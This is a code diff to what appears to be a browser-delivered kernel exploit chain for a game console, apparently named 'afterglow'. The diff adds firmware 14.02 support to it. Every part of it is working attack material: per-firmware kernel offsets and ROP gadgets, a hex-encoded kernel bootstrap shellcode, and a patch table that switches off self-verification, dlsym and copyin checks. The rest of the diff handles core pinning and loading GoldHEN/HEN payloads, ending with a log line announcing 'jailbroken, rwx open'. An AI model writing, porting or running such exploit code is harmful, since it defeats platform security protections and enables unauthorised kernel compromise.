@@ -70,13 +70,27 @@ const S = {
   cpuset_setaffinity: 488, dynlib_get_list: 592, dynlib_get_info: 593,
 };
 
-/* offsets into the kernel image, firmware 14.00 */
-const K = {
-  anchor:    0x00e6c60,   /* the lock the leak hands us */
-  swap_rbp:  0x0a80f68,   /* xchg rbp,rax ; ret */
-  prison0:   0x111fa18,   /* holds a pointer to prison0, so read it */
-  rootvnode: 0x2136e90,
+/* offsets into the kernel image, one table per firmware */
+const FIRMWARE = {
+  "14.00": {
+    anchor:    0x00e6c60,   /* the lock the leak hands us */
+    swap_rbp:  0x0a80f68,   /* xchg rbp,rax ; ret */
+    prison0:   0x111fa18,   /* holds a pointer to prison0, so read it */
+    rootvnode: 0x2136e90,
+    padding:   0x0b39d98,   /* start of the zero run behind kernel text */
+    ghKmem:    0x0466540,
+  },
+  "14.02": {
+    anchor:    0x00e6c30,   /* -0x30 from 14.00 -- the one that moves backwards */
+    swap_rbp:  0x0a81478,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b3a298,
+    ghKmem:    0x0466920,
+  },
 };
+
+let K = null;
 
 /* offsets into libSceLibcInternal, with the bytes that must be found there */
 const GADGETS = {
@@ -119,30 +133,74 @@ const TUNE = {
    those, and one short of that never lands in the right bucket. */
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
 
-const BOOTSTRAP =
-    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
-  + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
-  + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
-  + "488991882d1001c781ac2d100101000000c681daaa1f0037c681ddaa1f00370f"
-  + "20c0480d000001000f22c031c0c3";
+const BOOTSTRAP_TABLE = {
+  "14.00":
+      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c681daaa1f0037c681ddaa1f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "14.02":
+      "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c681daae1f0037c681ddae1f00370f"
+    + "20c0480d000001000f22c031c0c3",
+};
 
-const PATCHES = [
-  [0x0000acd, "eb",       "bcopy"],
-  [0x02bd79d, "eb",       "bzero"],
-  [0x02bd7e1, "eb",       "pagezero"],
-  [0x02bd85d, "eb",       "memcpy"],
-  [0x02bd8a1, "eb",       "pagecopy"],
-  [0x02bda4d, "eb",       "copyin"],
-  [0x02bdefd, "eb",       "copyinstr"],
-  [0x02bdfcd, "eb",       "copystr"],
-  [0x01b7a43, "eb04",     "dlsym, first check"],
-  [0x01b7a53, "eb04",     "dlsym, second check"],
-  [0x01b7a73, "90e9",     "dlsym, nop and jump"],
-  [0x01b7504, "90e9",     "load_prx"],
-  [0x01b7ab8, "90e93c01", "dlsym, open it to every caller"],
-  [0x0628684, "eb00",     "self verification"],
-  [0x0628f6f, "eb00",     "delayed panic on suspend"],
-];
+let BOOTSTRAP = null;
+let FW_KEY = "";
+
+function setFirmware(fw) {
+  const f = FIRMWARE[fw];
+  if (!f || !PATCH_TABLE[fw] || !BOOTSTRAP_TABLE[fw]) return false;
+  K = f;
+  PADDING = f.padding;
+  PATCHES = PATCH_TABLE[fw];
+  BOOTSTRAP = BOOTSTRAP_TABLE[fw];
+  GH.rvaKmem = f.ghKmem;
+  FW_KEY = fw;
+  return true;
+}
+
+const PATCH_TABLE = {
+  "14.00": [
+    [0x0000acd, "eb",       "bcopy"],
+    [0x02bd79d, "eb",       "bzero"],
+    [0x02bd7e1, "eb",       "pagezero"],
+    [0x02bd85d, "eb",       "memcpy"],
+    [0x02bd8a1, "eb",       "pagecopy"],
+    [0x02bda4d, "eb",       "copyin"],
+    [0x02bdefd, "eb",       "copyinstr"],
+    [0x02bdfcd, "eb",       "copystr"],
+    [0x01b7a43, "eb04",     "dlsym, first check"],
+    [0x01b7a53, "eb04",     "dlsym, second check"],
+    [0x01b7a73, "90e9",     "dlsym, nop and jump"],
+    [0x01b7504, "90e9",     "load_prx"],
+    [0x01b7ab8, "90e93c01", "dlsym, open it to every caller"],
+    [0x0628684, "eb00",     "self verification"],
+    [0x0628f6f, "eb00",     "delayed panic on suspend"],
+  ],
+  "14.02": [
+    [0x0000acd, "eb",       "bcopy"],
+    [0x02bda9d, "eb",       "bzero"],
+    [0x02bdae1, "eb",       "pagezero"],
+    [0x02bdb5d, "eb",       "memcpy"],
+    [0x02bdba1, "eb",       "pagecopy"],
+    [0x02bdd4d, "eb",       "copyin"],
+    [0x02be1fd, "eb",       "copyinstr"],
+    [0x02be2cd, "eb",       "copystr"],
+    [0x01b7c63, "eb04",     "dlsym, first check"],
+    [0x01b7c73, "eb04",     "dlsym, second check"],
+    [0x01b7c93, "90e9",     "dlsym, nop and jump"],
+    [0x01b7724, "90e9",     "load_prx"],
+    [0x01b7cd8, "90e93c01", "dlsym, open it to every caller"],
+    [0x0628b04, "eb00",     "self verification"],
+    [0x06293ef, "eb00",     "delayed panic on suspend"],
+  ],
+};
+
+let PATCHES = null;
 
 /* ------------------------------------------------------------- the host */
 
@@ -160,12 +218,13 @@ function say(fmt) { host().mark("AG", fmt); }
    nothing still works. */
 function patchSetUrl() {
   const h = host();
-  return (h.patchSet) || "bin/patches/1400.bin";
+  return h.patchSet || ("bin/patches/" + (FW_KEY || "14.00").replace(".", "") + ".bin");
 }
 function enablerUrl(which) {
   const h = host();
   const p = h.enablers || {};
   if (which === "goldhen") return p.goldhen || "bin/goldhen.bin";
+  if (p.hen === null) return null;
   return p.hen || "bin/hen.bin";
 }
 
@@ -798,16 +857,33 @@ function pinCore() {
   let rv = sc(S.cpuset_getaffinity, 3, 1, -1, 16, mask.at).i32;
   if (rv !== 0) return { ok: false, note: "getaffinity rv=" + rv };
 
-  let core = -1, allowed = [];
+  const allowed = [];
   for (let b = 0; b < 128; b++) {
-    if ((mask.u8[b >> 3] >> (b & 7)) & 1) { if (core < 0) core = b; allowed.push(b); }
+    if ((mask.u8[b >> 3] >> (b & 7)) & 1) allowed.push(b);
   }
-  if (core < 0) return { ok: false, note: "no core in the mask" };
+  if (!allowed.length) return { ok: false, note: "no core in the mask" };
 
-  mask.u8.fill(0);
-  mask.u8[core >> 3] = 1 << (core & 7);
-  rv = sc(S.cpuset_setaffinity, 3, 1, -1, 16, mask.at).i32;
-  return { ok: rv === 0, core: core, allowed: allowed.join(","), note: "setaffinity rv=" + rv };
+  /* Try every allowed core in turn, not just the lowest. */
+  const tried = [];
+  for (let i = 0; i < allowed.length; i++) {
+    const core = allowed[i];
+    mask.u8.fill(0);
+    mask.u8[core >> 3] = 1 << (core & 7);
+    rv = sc(S.cpuset_setaffinity, 3, 1, -1, 16, mask.at).i32;
+    tried.push(core + ":rv" + rv);
+    if (rv === 0) {
+      return {
+        ok: true, core: core, allowed: allowed.join(","),
+        note: tried.length > 1
+          ? "setaffinity ok after " + tried.join(" ")
+          : "setaffinity rv=0",
+      };
+    }
+  }
+  return {
+    ok: false, allowed: allowed.join(","),
+    note: "every allowed core refused: " + tried.join(" "),
+  };
 }
 
 /* ------------------------------------------------------- the payload */
@@ -855,13 +931,19 @@ async function fetchBytes(url, tag) {
    GoldHEN up (FTP answered) but left it running without its patches. */
 async function runPatchSet(room) {
   const c = host();
+  const skip = c.params && c.params.get("patchset");
+  if (skip === "0") {
+    say("[g] [0] patch set skipped on request -- the payload installs its own");
+    return true;
+  }
   let pset = null;
   try {
     const r2 = await fetch(patchSetUrl());
     if (r2.ok) pset = new Uint8Array(await r2.arrayBuffer());
   } catch (e) {}
   if (!pset || !pset.length) {
-    say("[g] the patch set is not available -- GoldHEN would run without the patches it expects");
+    say("[g] no patch set for firmware " + FW_KEY
+        + " -- GoldHEN will not be started without it");
     return false;
   }
   if (pset.length > 0x400 - 0xc0) {
@@ -1267,7 +1349,7 @@ async function loadGoldhen(url, k, kbase, room, vorab) {
 
    In a browser this is not optional and not something to do later: the page
    can go away at any moment, and that moment is the one that hangs. */
-const PADDING = 0x0b39d98;
+let PADDING = 0;   /* set by setFirmware */
 const OFF_STUB = 0x100, OFF_DEVS = 0x110, OFF_QUEUES = 0x170;
 const RET0 = 0x00c3c031;             /* xor eax,eax ; ret */
 
@@ -1432,6 +1514,10 @@ function teardown(k, kbase, ofs, devs, queues, room) {
    a unit is only spent when its clone is freed, and nothing is freed here. */
 export function probeAfterglow(ctx) {
   STATE.ctx = ctx;
+  if (!setFirmware(ctx && ctx.fw)) {
+    if (ctx && ctx.mark) ctx.mark("AG", "no kernel stage for firmware " + (ctx && ctx.fw) + " -- refusing");
+    return { ok: false, reasons: ["unsupported firmware " + (ctx && ctx.fw)] };
+  }
   const out = { ok: false, reasons: [] };
   const no = function (why) { out.reasons.push(why); };
 
@@ -1587,7 +1673,7 @@ async function attempt(ctx, opts) {
   STATE.retry = false;
   /* No " -- " and no ". " in here: this page's logger folds those away as
      prose, and the one line that says what is running should survive it. */
-  say("afterglow kernel stage: firmware 14.00 on the GamerReady host");
+  say("afterglow kernel stage: firmware " + FW_KEY + " on the GamerReady host");
 
   const missing = seedStubs();
   if (missing.length) {
@@ -2062,9 +2148,17 @@ async function attempt(ctx, opts) {
      arrive as paths -- a name here is a choice, not a URL. */
   const want = (ctx.params && ctx.params.get("payload")) || "";
   if (want !== "" && want !== "0") {
-    iface.payload = (want === "goldhen")
-      ? await loadEnabler(enablerUrl("goldhen"), k, kbase, hostFree)
-      : await loadPayload(enablerUrl("hen"));
+    if (want === "goldhen") {
+      iface.payload = await loadEnabler(enablerUrl("goldhen"), k, kbase, hostFree);
+    } else {
+      const henUrl = enablerUrl("hen");
+      if (!henUrl) {
+        say("[p] no HEN payload configured for firmware " + FW_KEY);
+        iface.payload = false;
+      } else {
+        iface.payload = await loadPayload(henUrl);
+      }
+    }
   }
   say("done -- jailbroken, rwx open, syscall 11 is a kexec gate"
       + (iface.payload ? ", enabler running" : ""));
@@ -2078,6 +2172,12 @@ async function attempt(ctx, opts) {
    and costs only triggers. A spent budget, or anything that already touched
    the kernel, is not retried. */
 export async function runAfterglow(ctx, opts) {
+  /* Every address above is firmware specific. Without a table for this one
+     the chain would write foreign offsets into the kernel. */
+  if (!setFirmware(ctx && ctx.fw)) {
+    if (ctx && ctx.mark) ctx.mark("AG", "no kernel stage for firmware " + (ctx && ctx.fw) + " -- refusing");
+    return false;
+  }
   const max = (opts && opts.tries) || 4;
   for (let n = 1; n <= max; n++) {
     const r = await attempt(ctx, opts);
